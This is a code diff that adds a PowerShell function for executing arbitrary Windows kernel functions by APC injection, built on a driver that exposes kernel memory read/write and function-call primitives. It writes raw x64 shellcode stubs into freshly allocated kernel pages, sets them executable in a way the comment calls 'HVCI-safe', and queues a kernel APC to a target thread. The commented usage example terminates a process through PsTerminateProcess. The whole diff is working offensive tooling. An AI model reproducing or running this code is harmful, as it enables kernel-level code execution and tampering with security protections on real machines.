@@ -3118,6 +3118,116 @@ function Get-ThreadInfo {
     }
     $threads
 }
+
+# Execute arbitrary kernel function via APC injection into target process thread
+<#
+Clear-Host; 
+Write-Host
+
+$hFile  = Get-DriverHandle -FileName KernelHelper
+$ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id;
+Start-Sleep -Milliseconds 500
+
+try {
+  $ntBase = [Int64](Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe' | select -ExpandProperty ImageBase)
+  $FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
+  $eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
+  $Params = $([Int64]$eProc, 0L)
+Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
+} finally {
+  Release-IntPtr -handle $hFile -Method NtHandle
+}
+#>
+function Inject-ThreadApc {
+    param(
+        [Parameter(Mandatory)][IntPtr]$Handle,
+        [Parameter(Mandatory)][Int32]$ProcessId,
+        [Parameter(Mandatory)][Int64]$FunctionVA,
+        [Int64[]]$Args = @(),
+        [switch]$UserMode
+    )
+
+    $ntBase   = [Int64](Get-KernelModuleInfo -Handle $Handle -ModuleName 'ntoskrnl.exe').ImageBase
+    $initVA   = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'KeInitializeApc')
+    $insertVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'KeInsertQueueApc')
+    $mmaipVA  = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'MmAllocateIndependentPages')
+    $mmspVA   = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'MmSetPageProtection')
+    $mmfipVA  = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'MmFreeIndependentPages')
+
+    # Resolve thread from PID
+    $threads = Get-ThreadInfo -Handle $Handle -ProcessID $ProcessId
+    $ThreadAddress = [Convert]::ToInt64(($threads[0].PETHREAD -replace '^0x',''), 16)
+    if ($ThreadAddress -eq 0) { Write-Error "No threads found for PID $ProcessId"; return }
+
+    # Code page (RW - write stubs - RX)
+    $codePage = (Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmaipVA -Args @(0x1000L, 0xFFFFFFFFL)).ReturnValue
+    if ($codePage -eq 0) { Write-Error "MmAllocateIndependentPages (code) failed"; return }
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmspVA -Args @($codePage, 0x1000L, 0x04L) | Out-Null
+
+    # Data page (RW — stays writable for return value write-back)
+    $dataPage = (Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmaipVA -Args @(0x1000L, 0xFFFFFFFFL)).ReturnValue
+    if ($dataPage -eq 0) {
+        Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmfipVA -Args @($codePage, 0x1000L) | Out-Null
+        Write-Error "MmAllocateIndependentPages (data) failed"; return
+    }
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmspVA -Args @($dataPage, 0x1000L, 0x04L) | Out-Null
+
+    # KernelRoutine stub (ret)
+    Write-KernelVaMemory -Handle $Handle -TargetVA $codePage -Bytes @(0xC3) | Out-Null
+
+    # NormalRoutine stub — reads param struct at rcx, calls [rcx+0] with up to 12 args
+    Write-KernelVaMemory -Handle $Handle -TargetVA ($codePage + 0x100) -Bytes @(
+        0x55, 0x48,0x8B,0xE9, 0x48,0x83,0xEC,0x60,
+        0x48,0x8B,0x4D,0x08, 0x48,0x8B,0x55,0x10, 0x4C,0x8B,0x45,0x18, 0x4C,0x8B,0x4D,0x20,
+        0x48,0x8B,0x45,0x28, 0x48,0x89,0x44,0x24,0x20,
+        0x48,0x8B,0x45,0x30, 0x48,0x89,0x44,0x24,0x28,
+        0x48,0x8B,0x45,0x38, 0x48,0x89,0x44,0x24,0x30,
+        0x48,0x8B,0x45,0x40, 0x48,0x89,0x44,0x24,0x38,
+        0x48,0x8B,0x45,0x48, 0x48,0x89,0x44,0x24,0x40,
+        0x48,0x8B,0x45,0x50, 0x48,0x89,0x44,0x24,0x48,
+        0x48,0x8B,0x45,0x58, 0x48,0x89,0x44,0x24,0x50,
+        0x48,0x8B,0x45,0x60, 0x48,0x89,0x44,0x24,0x58,
+        0xFF,0x55,0x00, 0x48,0x89,0x45,0x68,
+        0x48,0x83,0xC4,0x60, 0x5D, 0xC3
+    ) | Out-Null
+
+    # Flip code page to RX (HVCI-safe)
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmspVA -Args @($codePage, 0x1000L, 0x20L) | Out-Null
+
+    # Param struct on data page: [+0 FunctionVA] [+8..+60 Args1-12] [+68 ReturnValue]
+    $buf = [byte[]]::new(0x70)
+    [BitConverter]::GetBytes([Int64]$FunctionVA).CopyTo($buf, 0)
+    if ($Args -and $Args.Count -gt 0) {
+        for ($i = 0; $i -lt [Math]::Min($Args.Count, 12); $i++) {
+            [BitConverter]::GetBytes([Int64]$Args[$i]).CopyTo($buf, 8 + $i * 8)
+        }
+    }
+    $structVA = $dataPage
+    Write-KernelVaMemory -Handle $Handle -TargetVA $structVA -Bytes $buf | Out-Null
+
+    # KAPC + init + insert
+    $kapc = (New-KernelPoolAlloc -Handle $Handle -Size 0x58 -PoolTag 'ApcK').KernelAddress
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $initVA -Args @(
+        $kapc, $ThreadAddress, 0L, [Int64]$codePage, 0L,
+        [Int64]($codePage + 0x100), $(if ($UserMode) {1L} else {0L}), [Int64]$structVA
+    ) | Out-Null
+
+    $inserted = (Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $insertVA -Args @($kapc, 0L, 0L, 0L)).ReturnValue -ne 0
+
+    $retVal = 0L
+    if ($inserted) {
+        Start-Sleep -Milliseconds 200
+        $b = (Read-KernelVaToUserAlloc -Handle $Handle -TargetVA ($structVA + 0x68) -Size 8).Bytes
+        if ($b) { $retVal = [BitConverter]::ToInt64($b, 0) }
+    }
+
+    # Cleanup both pages + KAPC
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmfipVA -Args @($codePage, 0x1000L) | Out-Null
+    Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmfipVA -Args @($dataPage, 0x1000L) | Out-Null
+    Free-KernelPoolAlloc -Handle $Handle -KernelAddress $kapc | Out-Null
+
+    [PSCustomObject]@{ Inserted = $inserted; ReturnValue = $retVal; NTSTATUS = '0x{0:X8}' -f [UInt32]($retVal -band 0xFFFFFFFF) }
+}
 #endregion
 #region Port & MSR
 # IOCTL_PORT_READ (0x807 -> 0x22201C) | Size: 8 bytes
@@ -6789,6 +6899,13 @@ try {
 
     # Get Thread Info For Specific Process
     #Get-ThreadInfo -Handle $hFile -ProcessID $PID -Format
+
+    # Execute arbitrary kernel function via APC injection into target process thread
+    #$ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
+    #$FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
+    #$eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
+    #$Params = $([Int64]$eProc, 0L)
+    #Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
 
     # Parse object directory
     # Parse-ObjectDirectory -Handle $hFile
